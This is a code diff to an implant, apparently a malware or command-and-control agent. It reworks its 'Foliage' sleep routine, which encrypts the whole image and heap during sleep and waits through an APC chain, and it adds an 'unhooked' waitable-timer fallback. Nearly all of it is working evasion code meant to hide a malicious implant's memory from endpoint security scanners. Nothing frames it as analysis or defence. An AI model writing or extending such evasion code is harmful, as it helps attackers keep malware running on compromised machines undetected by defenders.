@@ -308,6 +308,27 @@ VOID ImplantFree(PVOID ptr) {
     HeapFree(g_hImplantHeap, 0, ptr);
 }
 
+// Unhooked waitable-timer wait used when the Foliage APC chain is unavailable
+static VOID TimerSleep(DWORD dwMs) {
+#ifndef CREATE_WAITABLE_TIMER_HIGH_RESOLUTION
+#define CREATE_WAITABLE_TIMER_HIGH_RESOLUTION 0x00000002
+#endif
+    HANDLE hTimer = CreateWaitableTimerExW(NULL, NULL,
+                        CREATE_WAITABLE_TIMER_HIGH_RESOLUTION, TIMER_ALL_ACCESS);
+    if (!hTimer)
+        hTimer = CreateWaitableTimerW(NULL, TRUE, NULL);
+
+    if (hTimer) {
+        LARGE_INTEGER liDue;
+        liDue.QuadPart = -((LONGLONG)dwMs * 10000);  // relative, 100ns units
+        if (SetWaitableTimer(hTimer, &liDue, 0, NULL, NULL, FALSE))
+            WaitForSingleObject(hTimer, INFINITE);
+        CloseHandle(hTimer);
+    } else {
+        SpoofedSleep(dwMs);
+    }
+}
+
 VOID MaskedSleep(DWORD dwMs) {
     BYTE bKey = 0;
     BCryptGenRandom(NULL, &bKey, 1, BCRYPT_USE_SYSTEM_PREFERRED_RNG);
@@ -326,7 +347,8 @@ VOID MaskedSleep(DWORD dwMs) {
     }
     HeapUnlock(hHeap);
 
-    FoliageSleep(dwMs);
+    if (!FoliageSleep(dwMs))
+        TimerSleep(dwMs);
 
     ZeroMemory(&he, sizeof(he));
     HeapLock(hHeap);
@@ -389,15 +411,15 @@ static BOOL FoliageInitApi(PFOLIAGE_API pApi) {
 }
 
 // FoliageSleep obfuscates the whole image, sleeps via an APC chain, then
-// deobfuscates. Falls back to plain Sleep() if the chain cannot be built.
-VOID FoliageSleep(DWORD dwMs) {
+// deobfuscates. Returns FALSE if the chain cannot be built so the caller
+// can use an alternative wait mechanism.
+BOOL FoliageSleep(DWORD dwMs) {
     FOLIAGE_API api = { 0 };
-    if (!FoliageInitApi(&api)) {
-        SpoofedSleep(dwMs);
-        return;
-    }
+    if (!FoliageInitApi(&api))
+        return FALSE;
 
     NTSTATUS st          = 0;
+    BOOL     bWaited     = FALSE;
     STRING   Key         = { 0 };
     STRING   Img         = { 0 };
     BYTE     Rnd[16]     = { 0 };
@@ -482,10 +504,14 @@ VOID FoliageSleep(DWORD dwMs) {
     }
 
     // Resume the thread and trigger the chain; wait for it to finish.
-    api.NtAlertResumeThread(Thread, NULL);
-    api.NtSignalAndWaitForSingleObject(EvntSync, Thread, TRUE, NULL);
+    st = api.NtAlertResumeThread(Thread, NULL);
+    if (st >= 0) {
+        bWaited = TRUE;   // chain owns the image; never double-sleep
+        api.NtSignalAndWaitForSingleObject(EvntSync, Thread, TRUE, NULL);
+    }
 
 _out:
     if (Thread)    CloseHandle(Thread);
     if (EvntSync)  CloseHandle(EvntSync);
+    return bWaited;
 }
